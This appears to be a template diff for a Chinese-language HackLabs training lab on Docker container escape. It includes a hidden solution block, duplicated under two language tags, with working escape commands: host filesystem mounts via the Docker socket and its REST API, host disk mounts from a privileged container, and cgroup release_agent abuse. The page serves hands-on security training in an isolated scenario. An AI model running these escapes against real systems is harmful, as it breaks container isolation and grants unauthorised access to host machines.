@@ -1,0 +1,249 @@
+{% extends "base.html" %}
+{% block title %}容器逃逸 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  {% with messages = get_flashed_messages(with_categories=true) %}
+    {% if messages %}{% for category, msg in messages %}
+      <div class="alert-{{ category if category in ['success','warning','error'] else 'success' }} mb-4 text-sm font-mono">{{ msg }}</div>
+    {% endfor %}{% endif %}
+  {% endwith %}
+
+  <div class="hl-card mb-4">
+    <h2 class="font-semibold text-sm mb-3">实验描述</h2>
+    <p class="text-sm text-gray-300 mb-3">此实验使用隔离的 Docker-in-Docker 场景来练习容器逃逸，无需依赖 HackLabs 主容器。</p>
+    <p class="text-sm text-gray-300 mb-4">目标：进入受害容器，验证 Docker 套接字访问，并在临时场景主机上执行逃逸技术。</p>
+
+    <div class="text-xs text-gray-400 mb-2">快速开始</div>
+    <pre class="text-xs font-mono whitespace-pre-wrap overflow-x-auto rounded-lg px-3 py-2.5" style="background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.08)"># 1) 启动隔离的临时环境（从项目根目录）
+docker compose -f docker-compose.docker-escape.yml up -d --build
+
+# 2) 进入实验的受害容器
+docker exec -it hacklabs-escape-victim sh</pre>
+  </div>
+
+  <div class="hl-card mb-4">
+    <h2 class="font-semibold text-sm mb-4" data-i18n="container_recon">受害容器侦察</h2>
+
+    <p class="text-sm text-gray-300 mb-3">在 <code>hacklabs-escape-victim</code> 内执行这些检查，以确认利用环境已就绪：</p>
+    <pre class="text-xs font-mono whitespace-pre-wrap overflow-x-auto rounded-lg px-3 py-2.5" style="background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.08)"># 1) 确认容器
+ls /.dockerenv &amp;&amp; echo "在容器内"
+
+# 2) 确认 Docker 套接字
+ls -la /var/run/docker.sock
+
+# 3) 确认 Docker 守护进程
+curl --unix-socket /var/run/docker.sock http://localhost/_ping
+
+# 4) 确认 Docker CLI
+which docker</pre>
+    <p class="text-xs text-gray-400 mt-2">注意：逃逸后可访问的主机是隔离临时场景的主机，而非运行 HackLabs 的主操作系统。</p>
+  </div>
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>前提条件 — 隔离的临时场景（推荐）</h3>
+    <p>如果主容器没有 <code>/var/run/docker.sock</code> 或 <code>docker</code>，请使用此隔离的 Docker-in-Docker 场景。它不会影响 HackLabs 的主环境。</p>
+    <pre># 1) 启动隔离的临时环境（从项目根目录）：
+  docker compose -f docker-compose.docker-escape.yml up -d --build
+
+  # 2) 进入实验的受害容器：
+  docker exec -it hacklabs-escape-victim sh</pre>
+
+    <h3>简单 — Docker 套接字逃逸</h3>
+    <p>Docker 套接字已挂载到容器内部。任何可访问该套接字的进程都能在主机上启动特权容器。</p>
+    <ol>
+      <li>确认你在容器内：
+        <pre># 可靠方法（适用于 cgroupsv1 和 cgroupsv2）：
+ls /.dockerenv &amp;&amp; echo "在容器内" || echo "未检测到"
+
+# 替代方法（仅 cgroupsv1 — 内核版本 >=6.x 可能返回空）：
+cat /proc/1/cgroup | grep -i docker</pre>
+      </li>
+      <li>验证套接字存在且守护进程有响应：
+        <pre>ls -la /var/run/docker.sock
+    curl --unix-socket /var/run/docker.sock http://localhost/_ping
+    # 套接字存在 + 响应正常 → 守护进程可访问</pre>
+      </li>
+      <li>检查 docker 二进制文件是否可用：
+        <pre>which docker
+# 如果没有，请使用 curl 通过 REST API（参见替代步骤）</pre>
+      </li>
+      <li>通过将主机文件系统挂载到新容器中来进行逃逸：
+        <pre>docker run -v /:/hostfs --rm -it alpine chroot /hostfs sh</pre>
+      </li>
+      <li>无 docker 二进制文件的替代方法（使用 REST API）：
+        <pre># 检查与守护进程的连接性：
+curl --unix-socket /var/run/docker.sock http://localhost/_ping
+
+# 列出可用镜像：
+curl --unix-socket /var/run/docker.sock http://localhost/images/json | python3 -m json.tool
+
+# 创建一个挂载了主机的特权容器：
+curl --unix-socket /var/run/docker.sock -X POST \
+  -H "Content-Type: application/json" \
+  -d '{"Image":"alpine","Cmd":["chroot","/hostfs","sh","-c","cat /root/root.txt"],"Binds":["/:/hostfs"]}' \
+  http://localhost/containers/create?name=escape
+
+# 启动容器并收集日志：
+curl --unix-socket /var/run/docker.sock -X POST http://localhost/containers/escape/start
+curl --unix-socket /var/run/docker.sock http://localhost/containers/escape/logs?stdout=1</pre>
+      </li>
+      <li>在 chroot 内部，你可以完全访问隔离场景的主机。读取实验标志：
+        <pre>cat /root/root.txt</pre>
+      </li>
+    </ol>
+
+    <h3>中等 — 特权容器逃逸</h3>
+    <p>容器以特权模式运行。可以访问所有主机设备。</p>
+    <ol>
+      <li>检查有效权能：
+        <pre>cat /proc/self/status | grep CapEff
+# 如果 CapEff != 0000000000000000 → 特权模式</pre>
+      </li>
+      <li>列出主机磁盘并挂载主磁盘：
+        <pre>fdisk -l
+mkdir /tmp/hostdisk
+mount /dev/sda1 /tmp/hostdisk
+# 如果 sda1 失败，尝试 sda、vda、xvda……</pre>
+      </li>
+      <li>chroot 到主机磁盘以获取具有完整访问权限的 shell：
+        <pre>chroot /tmp/hostdisk</pre>
+      </li>
+      <li>读取标志：
+        <pre>cat /root/root.txt</pre>
+      </li>
+    </ol>
+
+    <h3>困难 — Cgroup release_agent 滥用</h3>
+    <p>使用 cgroups 在主机上执行命令的高级技术，无需挂载磁盘。</p>
+    <ol>
+      <li>创建一个 cgroup 并配置 release_agent 指向主机上的脚本：
+        <pre>mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp && mkdir /tmp/cgrp/x
+echo 1 &gt; /tmp/cgrp/x/notify_on_release
+host_path=$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab)
+echo "$host_path/cmd" &gt; /tmp/cgrp/release_agent</pre>
+      </li>
+      <li>创建将在主机上执行的脚本：
+        <pre>echo '#!/bin/sh' &gt; /cmd
+echo "cat /root/root.txt &gt; ${host_path}/output" &gt;&gt; /cmd
+chmod a+x /cmd</pre>
+      </li>
+      <li>通过将进程添加到 cgroup 并终止它来触发执行：
+        <pre>sh -c "echo \$\$ &gt; /tmp/cgrp/x/cgroup.procs"
+sleep 1
+cat /output</pre>
+      </li>
+      <li>标志将出现在 <code>/output</code> 中：
+        <pre>cat /output</pre>
+      </li>
+    </ol>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">docker CLI</span> <span class="tools-badge">curl (Docker API)</span> <span class="tools-badge">fdisk/mount</span> <span class="tools-badge">cgroups</span> <span class="tools-badge">Deepce</span> <span class="tools-badge">CDK</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>前提条件 — 隔离的临时场景（推荐）</h3>
+    <p>如果主容器没有 <code>/var/run/docker.sock</code> 或 <code>docker</code>，请使用此隔离的 Docker-in-Docker 场景。它不会影响 HackLabs 的主环境。</p>
+    <pre># 1) 启动隔离的临时环境（从项目根目录）：
+  docker compose -f docker-compose.docker-escape.yml up -d --build
+
+  # 2) 进入实验的受害容器：
+  docker exec -it hacklabs-escape-victim sh</pre>
+
+    <h3>简单 — Docker 套接字逃逸</h3>
+    <p>Docker 套接字已挂载到容器内部。任何可访问该套接字的进程都能在主机上启动特权容器。</p>
+    <ol>
+      <li>确认你在容器内：
+        <pre># 可靠方法（适用于 cgroupsv1 和 cgroupsv2）：
+ls /.dockerenv &amp;&amp; echo "在容器内" || echo "未检测到"
+
+# 替代方法（仅 cgroupsv1 — 内核版本 >=6.x 可能返回空）：
+cat /proc/1/cgroup | grep -i docker</pre>
+      </li>
+      <li>验证套接字存在且守护进程有响应：
+        <pre>ls -la /var/run/docker.sock
+    curl --unix-socket /var/run/docker.sock http://localhost/_ping
+    # 套接字存在 + 响应正常 → 守护进程可访问</pre>
+      </li>
+      <li>检查 docker 二进制文件是否可用：
+        <pre>which docker
+# 如果没有，请使用 curl 通过 REST API（参见替代步骤）</pre>
+      </li>
+      <li>通过将主机文件系统挂载到新容器中来进行逃逸：
+        <pre>docker run -v /:/hostfs --rm -it alpine chroot /hostfs sh</pre>
+      </li>
+      <li>无 docker 二进制文件的替代方法（使用 REST API）：
+        <pre># 检查与守护进程的连接性：
+curl --unix-socket /var/run/docker.sock http://localhost/_ping
+
+# 列出可用镜像：
+curl --unix-socket /var/run/docker.sock http://localhost/images/json | python3 -m json.tool
+
+# 创建一个挂载了主机的特权容器：
+curl --unix-socket /var/run/docker.sock -X POST \
+  -H "Content-Type: application/json" \
+  -d '{"Image":"alpine","Cmd":["chroot","/hostfs","sh","-c","cat /root/root.txt"],"Binds":["/:/hostfs"]}' \
+  http://localhost/containers/create?name=escape
+
+# 启动容器并收集日志：
+curl --unix-socket /var/run/docker.sock -X POST http://localhost/containers/escape/start
+curl --unix-socket /var/run/docker.sock http://localhost/containers/escape/logs?stdout=1</pre>
+      </li>
+      <li>在 chroot 内部，你可以完全访问隔离场景的主机。读取实验标志：
+        <pre>cat /root/root.txt</pre>
+      </li>
+    </ol>
+
+    <h3>中等 — 特权容器逃逸</h3>
+    <p>容器以特权模式运行。可以访问所有主机设备。</p>
+    <ol>
+      <li>检查有效权能：
+        <pre>cat /proc/self/status | grep CapEff
+# 如果 CapEff != 0000000000000000 → 特权模式</pre>
+      </li>
+      <li>列出主机磁盘并挂载主磁盘：
+        <pre>fdisk -l
+mkdir /tmp/hostdisk
+mount /dev/sda1 /tmp/hostdisk
+# 如果 sda1 失败，尝试 sda、vda、xvda……</pre>
+      </li>
+      <li>chroot 到主机磁盘以获取具有完整访问权限的 shell：
+        <pre>chroot /tmp/hostdisk</pre>
+      </li>
+      <li>读取标志：
+        <pre>cat /root/root.txt</pre>
+      </li>
+    </ol>
+
+    <h3>困难 — Cgroup release_agent 滥用</h3>
+    <p>使用 cgroups 在主机上执行命令的高级技术，无需挂载磁盘。</p>
+    <ol>
+      <li>创建一个 cgroup 并配置 release_agent 指向主机上的脚本：
+        <pre>mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp && mkdir /tmp/cgrp/x
+echo 1 &gt; /tmp/cgrp/x/notify_on_release
+host_path=$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab)
+echo "$host_path/cmd" &gt; /tmp/cgrp/release_agent</pre>
+      </li>
+      <li>创建将在主机上执行的脚本：
+        <pre>echo '#!/bin/sh' &gt; /cmd
+echo "cat /root/root.txt &gt; ${host_path}/output" &gt;&gt; /cmd
+chmod a+x /cmd</pre>
+      </li>
+      <li>通过将进程添加到 cgroup 并终止它来触发执行：
+        <pre>sh -c "echo \$\$ &gt; /tmp/cgrp/x/cgroup.procs"
+sleep 1
+cat /output</pre>
+      </li>
+      <li>标志将出现在 <code>/output</code> 中：
+        <pre>cat /output</pre>
+      </li>
+    </ol>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">docker CLI</span> <span class="tools-badge">curl (Docker API)</span> <span class="tools-badge">fdisk/mount</span> <span class="tools-badge">cgroups</span> <span class="tools-badge">Deepce</span> <span class="tools-badge">CDK</span></div>
+  </div>
+</div>
+{% endblock %}
